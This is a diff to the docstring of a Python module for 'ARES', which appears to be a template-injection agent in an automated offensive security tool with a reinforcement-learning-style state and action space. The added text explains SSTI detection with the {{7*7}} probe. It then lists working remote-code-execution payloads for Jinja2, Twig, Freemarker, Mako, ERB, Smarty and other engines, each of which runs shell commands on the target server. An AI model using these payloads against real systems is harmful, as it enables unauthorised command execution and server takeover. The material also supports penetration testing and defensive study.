@@ -1,9 +1,40 @@
-"""ARES - Server-Side Template Injection Specialist
-Focuses on SSTI across Jinja2, Twig, Freemarker, and other engines.
-Knows the exact syntax trees to achieve code execution from template context.
+"""ARES - Server-Side Template Injection Specialist (SSTI)
+=============================================
+This specialist exploits template engines to achieve code execution.
+Template engines (Jinja2, Twig, Freemarker, etc.) render dynamic content
+in web pages. When user input is rendered as template code instead of
+plain text, we can inject template syntax that executes server-side code.
 
-State space: ~100 states (4 dimensions)
-Action space: 10 techniques
+HOW SSTI WORKS:
+  A vulnerable app renders: "Hello " + user_input using Jinja2
+  If user_input is "{{7*7}}" the page shows "Hello 49"
+  That means the template engine EVALUATED our input as code.
+  From there, we can traverse Python's class hierarchy to reach os.popen()
+  and execute arbitrary commands on the server.
+
+DETECTION: Send {{7*7}} — if the response contains 49 (not the literal
+string {{7*7}}), the template engine is evaluating our input.
+
+ENGINE-SPECIFIC RCE PATHS:
+  Jinja2:     {{cycler.__init__.__globals__.os.popen('id').read()}}
+  Twig:       {{_self.env.registerUndefinedFilterCallback('system')}}
+  Freemarker: <#assign ex="...Execute"?new()>${ex("id")}
+  Mako:       ${__import__('os').popen('id').read()}
+  ERB:        <%= system("id") %>
+  Handlebars: Complex prototype chain to require('child_process')
+  Velocity:   #set($x="")##$x.class.forName("java.lang.Runtime")...
+  Pug/Jade:   #{7*7} with code block injection
+  Smarty:     {php}system('id');{/php}
+
+STATE SPACE (4 dimensions, ~100 states):
+  1. template_engine: unk/jinja2/twig/freemarker/mako/erb/velocity
+  2. sandboxed:       unk/yes/no (is there a template sandbox?)
+  3. rce_path:        unk/class/config/import (which path to RCE?)
+  4. last_response:   rce/eval/err/nul (did math eval? class listing? RCE?)
+
+ACTION SPACE (18 techniques):
+  Detection, Jinja2 (6 variants), Twig, Freemarker, Mako, Velocity,
+  ERB, Handlebars, plus blind callback detection
 """
 
 from __future__ import annotations
